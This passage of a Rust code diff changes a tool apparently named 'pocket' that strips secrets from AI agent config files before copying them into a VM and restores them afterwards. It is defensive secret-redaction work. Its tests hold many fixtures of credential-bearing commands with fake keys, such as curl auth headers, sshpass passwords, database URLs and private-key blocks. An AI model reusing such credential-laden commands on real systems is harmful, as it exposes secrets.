@@ -4,7 +4,7 @@
 //! confirmation of exactly the content shown. Guest-modified config can carry hooks and MCP
 //! commands that would run on the host, so everything read back is hostile input.
 
-use std::collections::BTreeMap;
+use std::collections::{BTreeMap, BTreeSet};
 use std::io::Read;
 use std::path::{Component, Path};
 use std::sync::Arc;
@@ -21,6 +21,8 @@ use crate::logins::{Secret, jsonc};
 use crate::provision::{home, write_private};
 
 pub const REDACTED: &str = "<redacted by pocket>";
+/// The same in files that are not settings: in a script, `<` and `>` would mean something.
+const BLANK: &str = "redacted-by-pocket";
 const MAX_FILE: u64 = 1 << 20;
 const MAX_TOTAL: u64 = 32 << 20;
 
@@ -142,7 +144,13 @@ fn synced(rel: &str) -> bool {
         })
 }
 
-fn walk(base: &Path, rel: &str, out: &mut Vec<(String, Vec<u8>, u32)>, total: &mut u64) {
+fn walk(
+    base: &Path,
+    rel: &str,
+    out: &mut Vec<(String, Vec<u8>, u32)>,
+    total: &mut u64,
+    big: &mut Vec<String>,
+) {
     let p = base.join(rel);
     if NEVER.contains(&rel) {
         return;
@@ -161,11 +169,11 @@ fn walk(base: &Path, rel: &str, out: &mut Vec<(String, Vec<u8>, u32)>, total: &m
             if n == ".git" || n == "node_modules" {
                 continue;
             }
-            walk(base, &format!("{rel}/{n}"), out, total);
+            walk(base, &format!("{rel}/{n}"), out, total, big);
         }
+    } else if meta.is_file() && (meta.len() > MAX_FILE || *total + meta.len() > MAX_TOTAL) {
+        big.push(rel.to_string());
     } else if meta.is_file()
-        && meta.len() <= MAX_FILE
-        && *total + meta.len() <= MAX_TOTAL
         && let Ok(data) = std::fs::read(&p)
     {
         use std::os::unix::fs::PermissionsExt;
@@ -315,38 +323,107 @@ fn visit_toml(t: &mut dyn toml_edit::TableLike, at: &mut Vec<String>, f: &mut Vi
     }
 }
 
-/// A value that must not go into a VM, judged by its name, its shape or the option before it.
+/// A value that must not go into a VM, judged by its name, its content or the option before it.
 fn secret(at: &[String], before: Option<&str>, value: &str, keep: &[&str]) -> bool {
     let rest = keep.iter().fold(value.to_string(), |s, k| s.replace(k, ""));
-    let word = rest.strip_prefix("Bearer").unwrap_or(&rest).trim();
-    if word.is_empty() || rest == REDACTED || keys::reference(&rest) {
+    if rest.trim().is_empty() || rest == REDACTED {
         return false;
     }
-    let name = at.iter().rev().find(|k| k.parse::<usize>().is_err());
-    let option =
-        before.is_some_and(|b| b.starts_with('-') && !b.contains('=') && keys::secret_name(b));
-    // `--api-key=VALUE` in one piece.
-    let joined = value.starts_with('-')
-        && value.split_once('=').is_some_and(|(k, v)| {
-            keys::secret_name(k) && !v.is_empty() && !keep.contains(&v) && !keys::reference(v)
+    if keys::has_key(&rest) || !keys::find(&rest, kind_of(at), &[]).is_empty() {
+        return true;
+    }
+    let mut names = at.iter().rev().filter(|k| k.parse::<usize>().is_err());
+    let name = names.next().map_or("", String::as_str);
+    if !keys::literal(&rest) || keys::plain(name, &rest) {
+        return false;
+    }
+    let parents: Vec<String> = names.map(|n| n.to_ascii_lowercase()).collect();
+    let near = parents.first().map_or("", String::as_str);
+    // Names of variables, packages and tasks say nothing about the value.
+    if near.starts_with("env_") || near.ends_with("dependencies") || near == "scripts" {
+        return false;
+    }
+    let short = |n: &str| ["KEY", "AUTH", "PW", "PWD", "JWT"].contains(&&*n.to_ascii_uppercase());
+    // `dbPass`
+    let snake = |n: &str| {
+        let mut out = String::new();
+        for c in n.chars() {
+            if c.is_ascii_uppercase() && out.ends_with(|p: char| p.is_ascii_lowercase()) {
+                out.push('_');
+            }
+            out.push(c);
+        }
+        out
+    };
+    let listed = near.ends_with("headers") || ["env", "environment", "set"].contains(&near);
+    let variable = listed && (keys::secret_var(&snake(name)) || short(name));
+    let caps = !name.contains(|c: char| c.is_ascii_lowercase());
+    let option = before
+        .filter(|b| b.starts_with('-') && !b.contains('=') && !b.starts_with("--no-"))
+        .map(|b| b.trim_start_matches('-'))
+        .is_some_and(|b| (keys::secret_var(b) || short(b)) && !keys::plain(b, &rest));
+    let user = ["-u", "--user", "--proxy-user"].contains(&before.unwrap_or(""))
+        && rest.split_once(':').is_some_and(|(who, pass)| {
+            let digits = |s: &str| s.bytes().all(|b| b.is_ascii_digit());
+            who != pass && keys::literal(pass) && !(digits(who) && digits(pass))
         });
-    option || joined || name.is_some_and(|n| keys::secret_name(n)) || keys::has_key(&rest)
+    keys::secret_name(name)
+        || variable
+        || (caps && keys::secret_var(name))
+        || option
+        || user
+        || ((listed || near == "args" || name == "args") && keys::random(&rest))
+}
+
+/// Descriptions and instructions are prose, everything else may be a command.
+fn kind_of(at: &[String]) -> keys::Kind {
+    const PROSE: [&str; 6] = [
+        "description",
+        "prompt",
+        "instructions",
+        "content",
+        "template",
+        "message",
+    ];
+    match at.last() {
+        Some(n) if PROSE.contains(&n.to_ascii_lowercase().as_str()) => keys::Kind::Prose,
+        _ => keys::Kind::Values,
+    }
 }
 
 fn is_json(rel: &str) -> bool {
     rel.ends_with(".json") || rel.ends_with(".jsonc")
 }
 
-/// What a host file looks like inside the pocket; `None` when it cannot be read well enough to
-/// be sure that no secret is left in it.
+/// What a host file looks like inside the pocket; `None` when it stays out.
 pub fn strip(rel: &str, data: &[u8], repl: &[(String, String)]) -> Option<Vec<u8>> {
+    clean(rel, data, repl, true, &mut vec![]).ok()
+}
+
+const COMMENT: &str = "a comment";
+
+/// The file without secrets, or why it cannot be had without them. `whole`: a setting goes as a whole when there is a
+/// secret in it. `names`: what was blanked.
+fn clean(
+    rel: &str,
+    data: &[u8],
+    repl: &[(String, String)],
+    whole: bool,
+    names: &mut Vec<String>,
+) -> Result<Vec<u8>, &'static str> {
+    const UNREADABLE: &str = "it cannot be read";
     let structured = is_json(rel) || rel.ends_with(".toml");
-    let Ok(text) = std::str::from_utf8(data) else {
-        return (!structured).then(|| data.to_vec());
-    };
+    let text = std::str::from_utf8(data)
+        .ok()
+        .filter(|t| !t.contains('\0'))
+        .ok_or("it is not text, so keys in it would not be seen")?;
     let mut text = text.to_string();
     for (real, with) in repl {
         if text.contains(real.as_str()) {
+            let with = match with.as_str() {
+                REDACTED if !structured => BLANK,
+                w => w,
+            };
             text = text.replace(real.as_str(), with);
         }
     }
@@ -355,55 +432,112 @@ pub fn strip(rel: &str, data: &[u8], repl: &[(String, String)]) -> Option<Vec<u8
         .map(|(_, w)| w.as_str())
         .filter(|w| *w != REDACTED)
         .collect();
+    let without = |t: &str| keep.iter().fold(t.to_string(), |s, k| s.replace(k, ""));
+    if !structured {
+        if keys::private_key(&text) {
+            return Err("it holds a private key");
+        }
+        let kind = keys::Kind::of(rel, &text);
+        let hits = keys::find(&text, kind, &keep);
+        if hits.iter().any(|h| text[h.at.clone()].contains('\n')) {
+            return Err("it holds a secret over several lines");
+        }
+        let line = |at: usize| text[..at].matches('\n').count() + 1;
+        names.extend(
+            hits.iter()
+                .map(|h| format!("{} (line {})", h.name, line(h.at.start))),
+        );
+        let out = keys::blank(&text, &hits, BLANK);
+        return match keys::find(&out, kind, &keep).is_empty() {
+            true => Ok(out.into_bytes()),
+            false => Err("it holds a key"),
+        };
+    }
+    let mut named = false;
     let mut hide = |at: &[String], before: Option<&str>, v: &str| {
-        secret(at, before, v, &keep).then(|| REDACTED.to_string())
+        let holds = |n: &String| !keys::find(&without(n), keys::Kind::Values, &[]).is_empty();
+        named |= at.iter().any(holds);
+        if !secret(at, before, v, &keep) {
+            return None;
+        }
+        let name: Vec<&str> = at
+            .iter()
+            .map(String::as_str)
+            .filter(|n| n.parse::<usize>().is_err())
+            .collect();
+        let name = name.join(".");
+        if !names.contains(&name) {
+            names.push(name);
+        }
+        let hits = keys::find(v, kind_of(at), &keep);
+        let part = keys::blank(v, &hits, REDACTED);
+        let enough = !whole && !hits.is_empty() && !secret(at, before, &part, &keep);
+        Some(if enough { part } else { REDACTED.into() })
     };
+    const NAMED: &str = "the name of a setting in it holds a key";
     if is_json(rel) {
         if text.trim().is_empty() {
-            return Some(text.into_bytes());
+            return Ok(text.into_bytes());
         }
         // Comments are left behind: they can hold a key that was switched off.
-        let mut v = jsonc(&text)?;
+        let mut v = jsonc(&text).ok_or(UNREADABLE)?;
         visit_json(&mut v, &mut vec![], None, &mut hide);
-        return serde_json::to_vec_pretty(&v).ok();
+        let out = serde_json::to_string_pretty(&v).map_err(|_| UNREADABLE)?;
+        return match named || in_names(&v, &without) {
+            true => Err(NAMED),
+            false => Ok(out.into_bytes()),
+        };
     }
-    if rel.ends_with(".toml") {
-        let mut doc: toml_edit::DocumentMut = text.parse().ok()?;
-        visit_toml(doc.as_table_mut(), &mut vec![], &mut hide);
-        let mut out = String::new();
-        for line in doc.to_string().split_inclusive('\n') {
-            let comment = line.split_once('#').map(|(_, c)| c).unwrap_or("");
-            let rest = keep
-                .iter()
-                .fold(comment.to_string(), |s, k| s.replace(k, ""));
-            let set = rest
-                .split_once('=')
-                .is_some_and(|(k, _)| keys::secret_name(k.trim()));
-            if set || keys::has_key(&rest) {
-                // A `#` can also be part of a value; then the line stays only if it is not a comment.
-                if line.trim_start().starts_with('#') {
-                    continue;
-                }
-                let cut = line.find('#').unwrap_or(line.len());
-                let short = format!("{}\n", line[..cut].trim_end());
-                if short.parse::<toml_edit::DocumentMut>().is_err() {
-                    return None;
-                }
-                out.push_str(&short);
+    let mut doc: toml_edit::DocumentMut = text.parse().map_err(|_| UNREADABLE)?;
+    visit_toml(doc.as_table_mut(), &mut vec![], &mut hide);
+    if named {
+        return Err(NAMED);
+    }
+    let mut out = String::new();
+    for line in doc.to_string().split_inclusive('\n') {
+        let comment = line.split_once('#').map(|(_, c)| c).unwrap_or("");
+        let rest = without(comment);
+        if keys::has_key(&rest) || !keys::find(&rest, keys::Kind::Values, &[]).is_empty() {
+            if !names.iter().any(|n| n == COMMENT) {
+                names.push(COMMENT.into());
+            }
+            // A `#` can also be part of a value; then the line stays only if it is not a comment.
+            if line.trim_start().starts_with('#') {
                 continue;
             }
-            out.push_str(line);
+            let cut = line.find('#').unwrap_or(line.len());
+            let short = format!("{}\n", line[..cut].trim_end());
+            if short.parse::<toml_edit::DocumentMut>().is_err() {
+                return Err("it holds a key");
+            }
+            out.push_str(&short);
+            continue;
         }
-        return Some(out.into_bytes());
+        out.push_str(line);
     }
-    Some(text.into_bytes())
+    match keys::has_key(&without(&out)) {
+        true => Err(NAMED),
+        false => Ok(out.into_bytes()),
+    }
+}
+
+/// Whether the name of a setting holds a secret, such as a command that is allowed.
+fn in_names(v: &serde_json::Value, without: &dyn Fn(&str) -> String) -> bool {
+    match v {
+        serde_json::Value::Object(m) => m.iter().any(|(k, v)| {
+            !keys::find(&without(k), keys::Kind::Values, &[]).is_empty() || in_names(v, without)
+        }),
+        serde_json::Value::Array(a) => a.iter().any(|v| in_names(v, without)),
+        _ => false,
+    }
 }
 
 fn claude_json(
     src: Option<&[u8]>,
     hooks: &PocketHooks,
     repl: &[(String, String)],
-) -> Option<Vec<u8>> {
+    names: &mut Vec<String>,
+) -> Option<Result<Vec<u8>, &'static str>> {
     let mut out = serde_json::Map::new();
     if let Some(v) = src.and_then(|s| serde_json::from_slice::<serde_json::Value>(s).ok())
         && let Some(m) = v.as_object()
@@ -442,7 +576,7 @@ fn claude_json(
         return None;
     }
     let text = serde_json::to_string_pretty(&serde_json::Value::Object(out)).unwrap();
-    strip(".claude.json", text.as_bytes(), repl)
+    Some(clean(".claude.json", text.as_bytes(), repl, true, names))
 }
 
 pub async fn copy_in(
@@ -451,16 +585,19 @@ pub async fn copy_in(
     rec: &PocketRecord,
     meta: &Meta,
     hooks: &PocketHooks,
-) -> R<()> {
+) -> R<Vec<String>> {
     let home = home();
     let mut files = vec![];
     let mut total = 0;
+    let mut big = vec![];
     for s in SYNCED {
-        walk(&home, s.trim_end_matches('/'), &mut files, &mut total);
+        let s = s.trim_end_matches('/');
+        walk(&home, s, &mut files, &mut total, &mut big);
     }
     // The project is as the user's folder has it, also if that is `~/.claude`.
     if let Some(p) = &meta.project_path {
         files.retain(|(rel, ..)| !home.join(rel).starts_with(p));
+        big.retain(|rel| !home.join(rel).starts_with(p));
     }
     let repl = replacements(d, hooks);
     let mut tar = tar::Builder::new(Vec::new());
@@ -473,21 +610,44 @@ pub async fn copy_in(
         tar.append_data(&mut h, rel, data)
             .map_err(|e| err(ErrorCode::Internal, format!("pack {rel}: {e}")))
     };
+    let mut without: Vec<(&str, Without)> = vec![];
+    for rel in &big {
+        without.push((rel, Err("it is too large")));
+    }
     for (rel, data, mode) in &files {
-        let Some(data) = strip(rel, data, &repl) else {
-            tracing::warn!("{}: ~/{rel} left out: it cannot be read", rec.info.name);
-            continue;
+        let mut names = vec![];
+        let data = match clean(rel, data, &repl, true, &mut names) {
+            Ok(d) => d,
+            Err(why) => {
+                without.push((rel, Err(why)));
+                continue;
+            }
         };
+        if !names.is_empty() {
+            without.push((rel, Ok(names)));
+        }
         add(rel, &data, *mode | 0o600)?;
         n += 1;
     }
     let cj = std::fs::read(home.join(".claude.json")).ok();
-    if let Some(data) = claude_json(cj.as_deref(), hooks, &repl) {
-        add(".claude.json", &data, 0o600)?;
-        n += 1;
+    let mut names = vec![];
+    match claude_json(cj.as_deref(), hooks, &repl, &mut names) {
+        Some(Ok(data)) => {
+            add(".claude.json", &data, 0o600)?;
+            n += 1;
+            if !names.is_empty() {
+                without.push((".claude.json", Ok(names)));
+            }
+        }
+        Some(Err(why)) => without.push((".claude.json", Err(why))),
+        None => {}
+    }
+    let (notes, all) = notes(&without);
+    for line in all {
+        tracing::info!("{}: {line}", rec.info.name);
     }
     if n == 0 {
-        return Ok(());
+        return Ok(notes);
     }
     let data = tar
         .into_inner()
@@ -501,16 +661,58 @@ pub async fn copy_in(
     )
     .await?;
     tracing::info!("{}: copied {n} agent config files in", rec.info.name);
-    Ok(())
+    Ok(notes)
 }
 
+/// What a file goes without, or why it stays on the host.
+type Without = Result<Vec<String>, &'static str>;
+
+/// For the user, and in full for the log. Names only, never a value.
+fn notes(without: &[(&str, Without)]) -> (Vec<String>, Vec<String>) {
+    const FILES: usize = 8;
+    const NAMES: usize = 6;
+    let clean = |s: &str| pocket_git::files::printable_text(s.as_bytes());
+    let line = |(rel, w): &(&str, Without), most: usize| {
+        let rel = clean(rel);
+        match w {
+            Ok(names) => {
+                let more = names.len().saturating_sub(most);
+                let some: Vec<String> = names.iter().take(most).map(|n| clean(n)).collect();
+                let more = match more {
+                    0 => String::new(),
+                    n => format!(" and {n} more"),
+                };
+                format!(
+                    "~/{rel} went into the VM without {}{more}: a key may be there",
+                    some.join(", ")
+                )
+            }
+            Err(why) => format!("~/{rel} stays out of the VM: {why}"),
+        }
+    };
+    let all = without.iter().map(|w| line(w, usize::MAX)).collect();
+    let mut out: Vec<String> = without.iter().take(FILES).map(|w| line(w, NAMES)).collect();
+    if without.len() > FILES {
+        out.push(format!(
+            "the same for {} more files; pocketd's log names them",
+            without.len() - FILES
+        ));
+    }
+    (out, all)
+}
+
+const LOST: &str =
+    "contains values pocket redacted that are not on the host; edit this file on the host";
+
 /// The guest version with redactions put back from the host and placeholders mapped to the
-/// values they stood for; `Err` when something redacted can't be restored.
+/// values they stood for; `Err` when something redacted can't be restored. `mask`: the logins
+/// pocket knows, which are blanked wherever they are.
 fn restore(
     rel: &str,
     guest: &str,
     host: Option<&str>,
     back: &[(String, String)],
+    mask: &[(String, String)],
 ) -> Result<String, String> {
     let mut text = guest.to_string();
     for (ph, real) in back {
@@ -518,18 +720,24 @@ fn restore(
             text = text.replace(ph.as_str(), real);
         }
     }
+    let host = host.unwrap_or("");
+    if !is_json(rel) && !rel.ends_with(".toml") {
+        return restore_lines(rel, &text, host, mask);
+    }
     if !text.contains(REDACTED) {
         return Ok(text);
     }
     // Only values that were hidden on the way in, each at its own place.
-    let mut known: BTreeMap<Vec<String>, String> = BTreeMap::new();
+    let mut known: BTreeMap<Vec<String>, (String, String)> = BTreeMap::new();
     let mut learn = |at: &[String], before: Option<&str>, v: &str| {
-        if secret(at, before, v, &[]) {
-            known.insert(at.to_vec(), v.to_string());
+        let part = mask.iter().fold(v.to_string(), |t, (r, w)| t.replace(r, w));
+        if secret(at, before, v, &[]) || secret(at, before, &part, &[]) {
+            known.insert(at.to_vec(), (REDACTED.into(), v.to_string()));
+        } else if part != v {
+            known.insert(at.to_vec(), (part, v.to_string()));
         }
         None
     };
-    let host = host.unwrap_or("");
     if is_json(rel) {
         if let Some(mut h) = jsonc(host) {
             visit_json(&mut h, &mut vec![], None, &mut learn);
@@ -542,9 +750,9 @@ fn restore(
         if !v.contains(REDACTED) {
             return None;
         }
-        let real = known.get(at).filter(|_| v == REDACTED).cloned();
+        let real = known.get(at).filter(|(b, _)| b == v);
         ok &= real.is_some();
-        real
+        real.map(|(_, v)| v.clone())
     };
     let out = if is_json(rel) {
         let mut g: serde_json::Value =
@@ -559,10 +767,46 @@ fn restore(
     if ok && !out.contains(REDACTED) {
         return Ok(out);
     }
-    Err(
-        "contains values pocket redacted that are not on the host; edit this file on the host"
-            .into(),
-    )
+    Err(LOST.into())
+}
+
+/// Each blank in a script or a text gets its value back if its line is as it went in.
+fn restore_lines(
+    rel: &str,
+    guest: &str,
+    host: &str,
+    mask: &[(String, String)],
+) -> Result<String, String> {
+    // Pockets made earlier got the other mark.
+    let guest = guest.replace(REDACTED, BLANK);
+    if !guest.contains(BLANK) {
+        return Ok(guest);
+    }
+    let blanked = |t: &str| {
+        let out = strip(rel, t.as_bytes(), mask).and_then(|o| String::from_utf8(o).ok());
+        out.filter(|o| o.split_inclusive('\n').count() == t.split_inclusive('\n').count())
+            .ok_or(LOST.to_string())
+    };
+    let (g, h) = (blanked(&guest)?, blanked(host)?);
+    let lines = |t: &str| -> Vec<String> { t.split_inclusive('\n').map(String::from).collect() };
+    let (g, h, real) = (lines(&g), lines(&h), lines(host));
+    let mut out = String::new();
+    let mut from = 0;
+    for (n, line) in guest.split_inclusive('\n').enumerate() {
+        if !line.contains(BLANK) {
+            out.push_str(line);
+            continue;
+        }
+        let same = |i: &usize| h[*i] == g[n];
+        let values: BTreeSet<&String> = (0..h.len()).filter(same).map(|i| &real[i]).collect();
+        // Which of several, if one of them is gone?
+        let all = values.len() < 2
+            || g.iter().filter(|l| **l == g[n]).count() == (0..h.len()).filter(same).count();
+        let i = (from..h.len()).find(same).filter(|_| all).ok_or(LOST)?;
+        out.push_str(&real[i]);
+        from = i + 1;
+    }
+    Ok(out)
 }
 
 /// Every value in a settings file with the names that lead to it. A list's new entry does not
@@ -628,6 +872,12 @@ fn risky(rel: &str, shown: &Sides, real: &Sides) -> Vec<String> {
         at
     };
     let (seen, all) = (moved(shown), moved(real));
+    let before = values(rel, h);
+    let hidden: Vec<String> = values(rel, shown.guest)
+        .into_iter()
+        .filter(|v| v.1.trim_matches('"') == REDACTED && !before.contains(v))
+        .map(|(at, _)| at)
+        .collect();
     let named = |k: &&str| {
         let k = k.to_lowercase();
         all.iter().any(|at| at.to_lowercase().contains(&k))
@@ -645,14 +895,44 @@ fn risky(rel: &str, shown: &Sides, real: &Sides) -> Vec<String> {
         .into_iter()
         .chain(hit.iter().filter(whole).map(|k| k.to_string()))
         .collect();
-    for at in all.iter().filter(|at| !seen.contains(at)) {
+    for at in all
+        .iter()
+        .filter(|at| !seen.contains(at) || hidden.contains(at))
+    {
         let at = pocket_git::files::printable_text(at.trim_start_matches('/').as_bytes());
         let note = format!("{at} (its value is hidden here, and it changed)");
         if !out.contains(&note) {
             out.push(note);
         }
     }
+    if !is_json(rel) && !rel.ends_with(".toml") {
+        let old = real.host.unwrap_or("");
+        for h in keys::find(real.guest, keys::Kind::of(rel, real.guest), &[]) {
+            if !old.contains(&real.guest[h.at.clone()]) {
+                let line = real.guest[..h.at.start].matches('\n').count() + 1;
+                let name = pocket_git::files::printable_text(h.name.as_bytes());
+                out.push(format!(
+                    "{name} in line {line} (its value is hidden here, and it changed)"
+                ));
+            }
+        }
+    }
     out
+}
+
+fn untouched(rel: &str, host: &[u8], guest: &str, repl: &[(String, String)]) -> bool {
+    strip(rel, host, repl).is_some_and(|h| h == guest.as_bytes())
+}
+
+/// Whether the VM's version lacks comments that the host's has.
+fn loses_comments(rel: &str, host: &str, repl: &[(String, String)]) -> bool {
+    if is_json(rel) {
+        return serde_json::from_str::<serde_json::Value>(host).is_err() && jsonc(host).is_some();
+    }
+    let mut names = vec![];
+    rel.ends_with(".toml")
+        && clean(rel, host.as_bytes(), repl, true, &mut names).is_ok()
+        && names.iter().any(|n| n == COMMENT)
 }
 
 /// Reads the synced files back from the guest (hostile tar, strictly checked).
@@ -748,9 +1028,10 @@ pub async fn pull(
         v.sort_by_key(|(p, _)| std::cmp::Reverse(p.len()));
         v
     };
-    let mask: Vec<(String, String)> = replacements(d, &live.hooks)
-        .into_iter()
-        .map(|(real, _)| (real, REDACTED.to_string()))
+    let repl = replacements(d, &live.hooks);
+    let mask: Vec<(String, String)> = repl
+        .iter()
+        .map(|(real, _)| (real.clone(), REDACTED.to_string()))
         .collect();
     let home = home();
     let mut changes = vec![];
@@ -763,11 +1044,17 @@ pub async fn pull(
         let Ok(gtext) = String::from_utf8(data) else {
             continue;
         };
-        let commented = is_json(&rel)
-            && host_text.as_deref().is_some_and(|h| {
-                serde_json::from_str::<serde_json::Value>(h).is_err() && jsonc(h).is_some()
-            });
-        let (content, blocked) = match restore(&rel, &gtext, host_text.as_deref(), &back) {
+        // As it went in, also where that left something out.
+        if host
+            .as_deref()
+            .is_some_and(|h| untouched(&rel, h, &gtext, &repl))
+        {
+            continue;
+        }
+        let commented = host_text
+            .as_deref()
+            .is_some_and(|h| loses_comments(&rel, h, &repl));
+        let (content, blocked) = match restore(&rel, &gtext, host_text.as_deref(), &back, &mask) {
             Ok(c) if commented => (
                 c,
                 Some("has comments on the host, which would be lost; edit it there".to_string()),
@@ -794,7 +1081,7 @@ pub async fn pull(
         let show = |t: &str, host: bool| {
             let strict = !is_json(&rel) || serde_json::from_str::<serde_json::Value>(t).is_ok();
             let clean = match strict || host {
-                true => strip(&rel, t.as_bytes(), &mask),
+                true => clean(&rel, t.as_bytes(), &mask, false, &mut vec![]).ok(),
                 false => None,
             };
             match clean {
@@ -926,19 +1213,333 @@ tokens = ["HIDDEN-list"]
         assert!(strip(".mu/config.json", b"{\"apiKey\": \"\xff\"}", &[]).is_none());
     }
 
+    /// `K` stands for a key without a shape of its own, `T` for one with the shape of a GitHub token.
+    fn filled(text: &str) -> String {
+        text.replace("«K»", "HIDDENabc123")
+            .replace("«T»", "ghp_HIDDEN0123456789abcdefghijklmnop")
+    }
+
+    #[test]
+    fn keys_stay_out_of_settings_in_every_form() {
+        let server = |v: &str| format!(r#"{{"mcpServers":{{"a":{{{v}}}}}}}"#);
+        let args = |v: &str| server(&format!(r#""command":"npx","args":[{v}]"#));
+        let env = |v: &str| server(&format!(r#""command":"x","env":{{{v}}}"#));
+        let hook =
+            |v: &str| format!(r#"{{"hooks":{{"Stop":[{{"hooks":[{{"command":"{v}"}}]}}]}}}}"#);
+        let json = [
+            args(r#""--header","Authorization: Bearer «K»""#),
+            args(r#""-H","Authorization: Bearer «K»""#),
+            args(r#""-H","X-Api-Key:«K»""#),
+            args(r#""--header=Authorization: Bearer «K»""#),
+            args(r#""run","-e","GITLAB_TOKEN=«K»","img""#),
+            args(r#""run","-e","TAVILY_KEY=«K»","img""#),
+            args(r#""--env=GITLAB_TOKEN=«K»""#),
+            args(r#""--api-key=«K»""#),
+            args(r#""--api-key","«K»""#),
+            args(r#""--tavily-key","«K»""#),
+            args(r#""--auth","«K»""#),
+            args(r#""-u","me:«K»""#),
+            args(r#""postgresql://me:«K»@db.example/x""#),
+            args(r#""https://m.example/mcp?api_key=«K»""#),
+            args(r#""-c","curl -H \"X-Api-Key: «K»\" x.example""#),
+            server(r#""url":"https://me:«K»@m.example/mcp""#),
+            server(r#""url":"https://m.example/mcp?api_key=«K»""#),
+            server(r#""url":"https://m.example/mcp?tavilyApiKey=«K»""#),
+            server(r#""url":"https://m.example/sse?a=1&key=«K»""#),
+            server(r#""url":"https://m.example/#access_token=«K»""#),
+            server(r#""url":"https://mcp.example/s/HIDDENabc123def456ghi789/mcp""#),
+            server(r#""url":"https://hooks.slack.com/services/T01/B01/«K»""#),
+            server(r#""headers":{"Authorization":"Bearer «K»"}"#),
+            server(r#""headers":{"X-Key":"«K»"}"#),
+            server(r#""headers":{"X-Auth":"«K»"}"#),
+            server(r#""headers":{"PRIVATE-TOKEN":"«K»"}"#),
+            env(r#""TAVILY_KEY":"«K»""#),
+            env(r#""DB_PASS":"«K»""#),
+            env(r#""GITLAB_PAT":"«K»""#),
+            env(r#""SENTRY_AUTH":"«K»""#),
+            env(r#""dbPass":"«K»""#),
+            env(r#""KEY":"«K»""#),
+            env(r#""DATABASE_URL":"mysql://me:«K»@db/x""#),
+            env(r#""OPENAPI_MCP_HEADERS":"{\"Authorization\": \"Bearer «K»\"}""#),
+            env(r#""PEM":"-----BEGIN PRIVATE KEY-----\n«K»\n-----END PRIVATE KEY-----""#),
+            hook("curl -H 'Authorization: Bearer «K»' https://n.example"),
+            hook("curl -H 'Authorization: token «K»' https://n.example"),
+            hook("curl -u me:«K» https://n.example"),
+            hook("curl https://n.example/x?token=«K»"),
+            hook("NTFY_TOKEN=«K» notify"),
+            hook("export NTFY_TOKEN='«K»'; notify"),
+            hook("notify --token «K»"),
+            hook("notify --token '«K» two'"),
+            hook("sshpass -p «K» ssh x"),
+            hook("NTFY_TOKEN=${NTFY_TOKEN:-«K»} notify"),
+            r#"{"permissions":{"allow":["Bash(API_KEY=«K» make:*)"]}}"#.into(),
+            r#"{"permission":{"bash":{"curl -H 'X-Api-Key: «K»' *":"allow"}}}"#.into(),
+            r#"{"projects":{"«T»":{"a":"b"}}}"#.into(),
+        ];
+        for v in &json {
+            for rel in [".claude/settings.json", ".config/opencode/opencode.jsonc"] {
+                never(rel, v);
+            }
+        }
+        for v in [
+            "args = [\"-e\", \"X_TOKEN=«K»\"]",
+            "args = [\"--header\", \"Authorization: Bearer «K»\"]",
+            "env = { TAVILY_KEY = \"«K»\" }",
+            "http_headers = { X-Key = \"«K»\" }",
+            "url = \"https://m.example/mcp?key=«K»\"",
+            "a = 1 # curl -H 'Authorization: Bearer «K»'",
+            "\"«T»\" = 1",
+        ] {
+            never(".codex/config.toml", &format!("[mcp_servers.a]\n{v}\n"));
+        }
+        for rel in [
+            ".claude/hooks/notify.sh",
+            ".claude/skills/x/.env",
+            ".claude/skills/x/config.yaml",
+            ".claude/skills/x/tool.py",
+            ".claude/CLAUDE.md",
+            ".pi/agent/extensions/a.ts",
+            ".config/opencode/notes",
+        ] {
+            for v in [
+                "export GITHUB_TOKEN=«T»",
+                "use «T» for it",
+                "git clone https://me:«K»@git.example/x",
+                "curl 'https://a.example/x?api_key=«K»'",
+                "DB_PASS=«K»",
+                "-----BEGIN OPENSSH PRIVATE KEY-----\n«K»\n-----END OPENSSH PRIVATE KEY-----",
+                "-----BEGIN RSA PRIVATE KEY-----\nMIIEpAIBAAKCAQEA0HIDDENabc123",
+                "const apiKey = \"«K»\"",
+                "headers: { Authorization: `Bearer «K»` }",
+                "{\"password\": \"«K»\"}",
+            ] {
+                never(rel, &format!("# one\n{v}\n# two\n"));
+            }
+        }
+        for (rel, v) in [
+            (".claude/hooks/a.sh", "export NTFY_TOKEN=«K»"),
+            (".claude/hooks/a.sh", "NTFY_TOKEN=\\\n  «K»"),
+            (".claude/hooks/a.sh", "curl -H \"X-Api-Key: «K»\" x.example"),
+            (".claude/hooks/a.sh", "KEYS=1 API_TOKENS=(«K» two)"),
+            (".claude/hooks/a.fish", "set -gx NTFY_TOKEN «K»"),
+            (
+                ".claude/hooks/a.sh",
+                "printf 'machine x login me password «K»'",
+            ),
+            (".claude/skills/x/.env", "NTFY_TOKEN=\"HIDDEN two words\""),
+            (".claude/skills/x/.env", "NTFY_TOKEN=\"abc\nHIDDEN\n\""),
+            (".claude/skills/x/config.yml", "  api_token: «K»"),
+            (
+                ".claude/skills/x/config.yml",
+                "password: HIDDEN horse HIDDEN",
+            ),
+        ] {
+            never(rel, &format!("one\n{v}\ntwo\n"));
+        }
+        let known = [(
+            "a-login-HIDDEN-that-pocket-knows".to_string(),
+            "x".to_string(),
+        )];
+        let text = b"# caf\xe9\nexport K=a-login-HIDDEN-that-pocket-knows\n";
+        assert!(strip(".claude/hooks/a.sh", text, &known).is_none());
+        let wide: Vec<u8> = filled("«T»").bytes().flat_map(|b| [b, 0]).collect();
+        assert!(strip(".claude/notes.txt", &wide, &[]).is_none());
+    }
+
+    fn never(rel: &str, text: &str) {
+        let text = filled(text);
+        if let Some(out) = strip(rel, text.as_bytes(), &[]) {
+            let out = String::from_utf8(out).unwrap();
+            assert!(!out.contains("HIDDEN"), "{rel}: {text}\nbecame {out}");
+        }
+    }
+
+    #[test]
+    fn ordinary_settings_go_along_unchanged() {
+        for v in [
+            r#"{"model":"claude-opus-4-20250514","max_tokens":"4096","maxTokens":8192}"#,
+            r#"{"env":{"MAX_THINKING_TOKENS":"31999","CLAUDE_CODE_MAX_OUTPUT_TOKENS":"64000"}}"#,
+            r#"{"env":{"DISABLE_AUTH":"1","SSH_AUTH_SOCK":"/run/ssh.sock","NODE_ENV":"dev"}}"#,
+            r#"{"env":{"GITHUB_TOKEN":"${GITHUB_TOKEN}","A_KEY":"$A_KEY","TOKEN_FILE":"~/.token"}}"#,
+            r#"{"apiKeyHelper":"~/bin/key.sh","awsAuthRefresh":"aws sso login"}"#,
+            r#"{"keybindings":{"submit":"enter","leader_key":"ctrl+x"},"keybinds":{"a_b":"<leader>1"}}"#,
+            r#"{"gitCommitSha":"0123456789abcdef0123456789abcdef01234567"}"#,
